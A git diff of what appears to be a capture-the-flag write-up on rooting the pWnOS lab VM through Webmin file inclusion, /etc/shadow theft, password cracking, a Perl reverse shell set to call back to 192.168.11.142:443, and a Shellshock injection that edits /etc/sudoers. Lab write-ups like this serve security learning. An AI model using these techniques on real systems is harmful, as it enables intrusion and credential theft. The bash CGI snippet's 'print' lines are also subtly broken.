@@ -119,7 +119,7 @@ Host script results:
 ```
 From the initial results and nse script we can see some services and was able to enumerate the SMB a bit gathering the domain name and version of Samba. 
 
-###HTTP
+### HTTP
 Now moving to the web service on port 80, The page presented me with a message stating "Welcome to pWnOS homepage!" and a next button that lead me to a page that provided hint based on your skill level. I decided to run **Dirb** to see what other content is available that could help. 
 
 ```
@@ -194,7 +194,7 @@ osama:x:1002:1002::/home/osama:/bin/bash
 yomama:x:1003:1003::/home/yomama:/bin/bash
 ```
 
-###Webmin
+### Webmin
 
 Not being able to get much else back from the site on port 80, I went back to my scan and noticed we had another web service on port 10000. Upon arrival I discovered it was Webmin! Doing some research for known exploits I came across this one on[[Exploit-db|https://www.exploit-db.com/exploits/2017/]], but instead of using the perl script I decided to do it manually and verified it was vulnerable to a file inclusion here as well by getting the passwd file. For just giggles I wanted to see if there was a possibility if I could grab the **/etc/shadow** file. 
 
@@ -247,7 +247,7 @@ h4ckm3           (vmware)
 Use the "--show" option to display all of the cracked passwords reliably
 Session completed
 ```
-##Priv Escalation
+## Privilege Escalation
 
 Now that I was able to SSH into the server and remembering that I found a phpMyAdmin login, I decided to check out the config file in to see if I would be able grab the credentials to login to the admin panel.
 
@@ -302,14 +302,46 @@ drwx------  2 root bin   4.0K 2008-06-10 13:31 webmin
 drwxr-xr-x  3 root root  4.0K 2008-06-12 09:55 www
 
 ```
-So now that I know that the Webmin is running as **root**, I just need to find a place to that I can write to and use the file inclusion to call that file. Looking back at the source code on Webmin I noticed it was using a .CGI. Doing so research I found that .CGI uses [perl](h[perl](http://whatis.techtarget.com/fileformat/CGI-Common-gateway-interface-script). So I navigated to the /usr/share/webshells/perl directory and copied the perl reverse shell, changed the ip and port to 443, as well as the extension from pl to .cgi. Used wget to send it over to the web server. 
+So now that I know that the Webmin is running as **root**, I just need to find a place to that I can write to and use the file inclusion to call that file. Looking back at the source code on Webmin I noticed it was using a .CGI. Doing so research I found that .[CGI](https://users.cs.cf.ac.uk/Dave.Marshall/PERL/node188.html#SECTION002012000000000000000) uses [perl]([perl](http://whatis.techtarget.com/fileformat/CGI-Common-gateway-interface-script), C#, or unix scripts. So I navigated to the /usr/share/webshells/perl directory and copied the perl reverse shell, changed the ip and port to 443, as well as the extension from pl to .cgi. Used wget to send it over to the web server. 
 
 ```
+[root~/Documents/pWnOS]# cp /usr/share/webshells/perl/perl-reverse-shell.pl mine.cgi
+Thu May 18:19:48:28
+[root~/Documents/pWnOS]# nano mine.cgi
 
+# Where to send the reverse shell.  Change these.
+my $ip = '192.168.11.142';
+my $port = 443;
 
 ```
 
 Added executable permission to the file and using the Webmin exploit to call the reverse shell that I added to the vmware's home directory and once the shell connected I had root permission! ###**BOOM GAME OVER!!!**
 
 
-##Priv Escalation 2
+## Privilege Escalation 2
+
+Another method to privilege, while looking at the version of ubuntu it was quite outdate which made me think that it was possibly vulnerable to [shellshock](https://en.wikipedia.org/wiki/Shellshock_%28software_bug%29#CVE-2014-7186_and_CVE-2014-7187_Details). So tested the bash environment variable and my theory was correct.
+
+```
+vmware@ubuntuvm:~$ env X='() { :; }; echo "CVE-2014-6271 vulnerable"' bash -c date
+CVE-2014-6271 vulnerable
+Thu May 18 20:30:01 CDT 2017
+vmware@ubuntuvm:~$ 
+```
+
+So I create a quick bash script with the extension of .CGI in the **/tmp** directory.
+
+```
+#!/bin/bash
+print "Content-type: text/HMTL\n\n";
+print "<HTML>\n";
+print "<head><title>HEllo World!</title></head>\n";
+print "<BODY>\n";
+print "<h2>Hello World!</h2>\n";
+```
+
+Again I used the Webmin file inclusion to call the file I had created in the tmp directory and using [tamper data](https://addons.mozilla.org/en-US/firefox/addon/tamper-data/) I used  [shellshock](https://en.wikipedia.org/wiki/Shellshock_%28software_bug%29#CVE-2014-7186_and_CVE-2014-7187_Details) in the user-agent to add **vmware** to the **/etc/sudoers** file.
+
+
+Once it executed I was able to `sudo su` and was root!! 
+
